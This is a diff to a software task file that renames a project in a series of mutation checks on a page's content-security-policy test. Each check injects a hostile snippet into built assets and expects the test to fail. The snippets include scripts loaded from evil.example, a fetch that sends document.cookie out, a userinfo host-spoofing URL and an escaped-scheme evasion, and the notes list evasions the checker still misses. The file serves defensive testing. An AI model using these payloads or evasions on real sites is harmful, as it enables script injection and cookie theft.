@@ -18,51 +18,51 @@
   "dod": [
     {
       "check": "A remote origin in the stylesheet fails the policy check",
-      "verify": "b=$(mktemp) && cp web/dist/assets/*.css \"$b\" && c=$(ls web/dist/assets/*.css) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\n.probe{background:url(https://cdn.example/a.png)}';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$c\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$c\"; test $rc -ne 0; }"
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.css \"$b\" && c=$(ls web/dist/assets/*.css) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\n.probe{background:url(https://cdn.example/a.png)}';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$c\" && { docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$c\"; test $rc -ne 0; }"
     },
     {
       "check": "A data: URI in the stylesheet fails the policy check",
-      "verify": "b=$(mktemp) && cp web/dist/assets/*.css \"$b\" && c=$(ls web/dist/assets/*.css) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\n.probe{background:url(data:image/svg+xml;base64,AAAA)}';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$c\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$c\"; test $rc -ne 0; }"
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.css \"$b\" && c=$(ls web/dist/assets/*.css) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\n.probe{background:url(data:image/svg+xml;base64,AAAA)}';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$c\" && { docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$c\"; test $rc -ne 0; }"
     },
     {
       "check": "A remote origin reachable from the JS bundle fails the policy check",
-      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && j=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nfetch(\\\"https://telemetry.example/beacon\\\");';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$j\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$j\"; test $rc -ne 0; }"
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && j=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nfetch(\\\"https://telemetry.example/beacon\\\");';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$j\" && { docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$j\"; test $rc -ne 0; }"
     },
     {
       "check": "A script injected at runtime, pointing at a remote origin, fails the policy check",
-      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && j=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nvar s=document.createElement(\\\"script\\\");s.src=\\\"https://evil.example/t.js\\\";document.head.appendChild(s);';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$j\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$j\"; test $rc -ne 0; }"
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && j=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nvar s=document.createElement(\\\"script\\\");s.src=\\\"https://evil.example/t.js\\\";document.head.appendChild(s);';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$j\" && { docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$j\"; test $rc -ne 0; }"
     },
     {
       "check": "The unmutated page still passes, so the widened check is not simply red",
-      "verify": "docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact 2>&1 | grep -q 'test result: ok. 1 passed'"
+      "verify": "docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact 2>&1 | grep -q 'test result: ok. 1 passed'"
     },
     {
       "check": "An uppercase scheme is still a remote origin",
-      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nvar s=document.createElement(\\\"script\\\");s.src=\\\"HTTPS://evil.example/t.js\\\";';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nvar s=document.createElement(\\\"script\\\");s.src=\\\"HTTPS://evil.example/t.js\\\";';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
     },
     {
       "check": "A protocol-relative URL is still a remote origin",
-      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nvar s=document.createElement(\\\"script\\\");s.src=\\\"//evil.example/t.js\\\";';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nvar s=document.createElement(\\\"script\\\");s.src=\\\"//evil.example/t.js\\\";';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
     },
     {
       "check": "An allowlisted host used as userinfo does not excuse the real host",
-      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nfetch(\\\"https://vuejs.org@telemetry.example/b\\\");';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nfetch(\\\"https://vuejs.org@telemetry.example/b\\\");';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
     },
     {
       "check": "An allowlisted origin does not excuse an exfiltrating request to it",
-      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nfetch(\\\"https://vuejs.org/collect?d=\\\"+document.cookie);';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nfetch(\\\"https://vuejs.org/collect?d=\\\"+document.cookie);';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
     },
     {
       "check": "A data: URI with no media type is still a data: URI",
-      "verify": "b=$(mktemp) && cp web/dist/assets/*.css \"$b\" && f=$(ls web/dist/assets/*.css) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\n.probe{background:url(data:;base64,PHN2Zz48L3N2Zz4=)}';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.css \"$b\" && f=$(ls web/dist/assets/*.css) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\n.probe{background:url(data:;base64,PHN2Zz48L3N2Zz4=)}';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
     },
     {
       "check": "An uppercase data: URI is still a data: URI",
-      "verify": "b=$(mktemp) && cp web/dist/assets/*.css \"$b\" && f=$(ls web/dist/assets/*.css) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\n.probe{background:url(DATA:text/html;base64,AAAA)}';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.css \"$b\" && f=$(ls web/dist/assets/*.css) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\n.probe{background:url(DATA:text/html;base64,AAAA)}';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
     },
     {
       "check": "An escaped scheme is still a remote origin, so the unescaping is not deletable in silence",
-      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nvar s=document.createElement(\\\"script\\\");s.src=\\\"https:\\\\\\\\/\\\\\\\\/evil.example/t.js\\\";';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p eternia-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
+      "verify": "b=$(mktemp) && cp web/dist/assets/*.js \"$b\" && f=$(ls web/dist/assets/*.js) && python3 -c \"import sys;p=sys.argv[1];s=open(p).read();m=s+'\\nvar s=document.createElement(\\\"script\\\");s.src=\\\"https:\\\\\\\\/\\\\\\\\/evil.example/t.js\\\";';assert m!=s,'mutation did not apply';open(p,'w').write(m)\" \"$f\" && { docker compose run --rm dev cargo test -p katami-server --test assets the_served_page_violates_nothing_in_its_own_policy -- --exact >/dev/null 2>&1; rc=$?; cp \"$b\" \"$f\"; test $rc -ne 0; }"
     },
     {
       "check": "Format, lint, tests, harness and task schema still green",
@@ -78,7 +78,7 @@
   "estimate_h": 2,
   "manual_check": [
     {
-      "step": "docker compose run --rm dev cargo test -p eternia-server --test assets",
+      "step": "docker compose run --rm dev cargo test -p katami-server --test assets",
       "expect": "the asset tests pass, including the widened policy check"
     },
     {
@@ -157,6 +157,12 @@
       "agent": "human",
       "action": "annotated",
       "note": "Criterion added by the owner's orchestrator on the verifier's recommendation, and one claim corrected.\n\nas_a_browser_reads_it does two independent things: it unescapes \\/ and it lowercases. Criteria 6 and 11 pin the lowercasing; NOTHING pinned the unescaping, so replace(\"\\\\/\", \"/\") could be deleted with all twelve criteria green while the evasion reopened. That is the decorative shape the DoD exists to prevent, and it is the exact reason this task was returned the first time: evidence verified by hand is not a contract.\n\nCorrection to the implementer's earlier note, which claimed of the widened lookback that 'the direction of error is toward failing, not excusing'. The verifier falsified it: fetch(e?\"https://vuejs.org/c\":\"/a\") is EXCUSED, as are the array and wrapped-call forms. The honest statement is that FETCHING_FORMS is a syntax list AND the framing window can miss a genuine fetch -- both confined to the two allowlisted hosts, because any other host is caught regardless of syntax. A true drawback must not be dropped when a claim is restated.\n\nRecorded for the planner: every residual hole exists only because vuejs.org and www.w3.org are excused at all. If those two mentions could be removed at source or matched more narrowly than by whole host, the entire class disappears."
+    },
+    {
+      "ts": "2026-12-28T10:08:33Z",
+      "agent": "implementer",
+      "action": "note",
+      "note": "T-115 renamed the project from Eternia to Katami: the names in this task's checks, commands, manual steps and, unless it is done, scope now follow the code. What each criterion demands is unchanged."
     }
   ]
 }
